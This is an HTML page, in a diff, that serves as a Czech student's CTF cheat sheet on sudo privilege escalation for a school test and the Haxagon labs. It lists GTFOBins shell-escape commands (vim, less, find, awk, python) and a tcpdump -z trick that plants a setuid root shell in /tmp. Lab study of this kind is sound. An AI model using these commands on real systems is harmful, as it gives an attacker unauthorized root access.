@@ -1,0 +1,57 @@
+<!DOCTYPE html>
+<html lang="cs">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Můj CTF Cheat Sheet</title>
+    <link rel="stylesheet" href="style.css">
+</head>
+<body>
+    <div class="container">
+        <h1>🛡️ Můj CTF Cheat Sheet</h1>
+        <p class="subtitle">Osobní tahák pro školní test, Haxagon a etický hacking.</p>
+
+        <h2>🔥 1. Privilege Escalation (Sudo)</h2>
+        <p><strong>Cíl:</strong> Získat roota (administrátora) z běžného účtu.</p>
+
+        <h3>Krok 1: Průzkum (Vždy první!)</h3>
+        <pre><code>id
+sudo -l</code></pre>
+
+        <h3>Krok 2: Sudo Exploity (Z GTFOBins - záložka Sudo)</h3>
+        <p>Pokud v <code>sudo -l</code> uvidíš tyto programy, použij tyto příkazy:</p>
+        
+        <ul>
+            <li><strong>Vim:</strong> <code>sudo vim -c ':!/bin/sh'</code></li>
+            <li><strong>Less / More / Man:</strong> <code>sudo less /etc/passwd</code> (uvnitř napiš <code>!sh</code>)</li>
+            <li><strong>Find:</strong> <code>sudo find . -exec /bin/sh \; -quit</code></li>
+            <li><strong>Awk:</strong> <code>sudo awk 'BEGIN {system("/bin/sh")}'</code></li>
+            <li><strong>Python:</strong> <code>sudo python3 -c 'import os; os.system("/bin/sh")'</code></li>
+        </ul>
+
+        <h3>Krok 3: Složitější - Tcpdump (Ověřeno na Haxagonu)</h3>
+        <p>Pokud máš v <code>sudo -l</code> program <code>tcpdump</code>:</p>
+        <pre><code>echo 'cp /bin/sh /tmp/sh; chmod +s /tmp/sh' > /tmp/exploit
+sudo tcpdump -ln -i lo -w /dev/null -W 1 -G 1 -z /tmp/exploit -Z root
+/tmp/sh -p</code></pre>
+
+        <h3>Krok 4: Získání vlajky</h3>
+        <pre><code>whoami
+cat /root/flags/flag1</code></pre>
+
+        <hr>
+        <h2>📡 2. Command Injection (Doplnit)</h2>
+        <p><em>Zde bude postup pro vkládání příkazů přes formuláře.</em></p>
+
+        <h2>🐚 3. Reverse Shell (Doplnit)</h2>
+        <p><em>Zde bude postup pro navázání reverzního spojení.</em></p>
+
+        <hr>
+        <h3>💡 Různé tipy</h3>
+        <ul>
+            <li><strong>SSH chyba (starý server):</strong> <code>ssh -oHostKeyAlgorithms=+ssh-rsa user@IP</code></li>
+            <li><strong>Vytvoření dočasného souboru:</strong> <code>echo "text" > /tmp/soubor</code></li>
+        </ul>
+    </div>
+</body>
+</html>
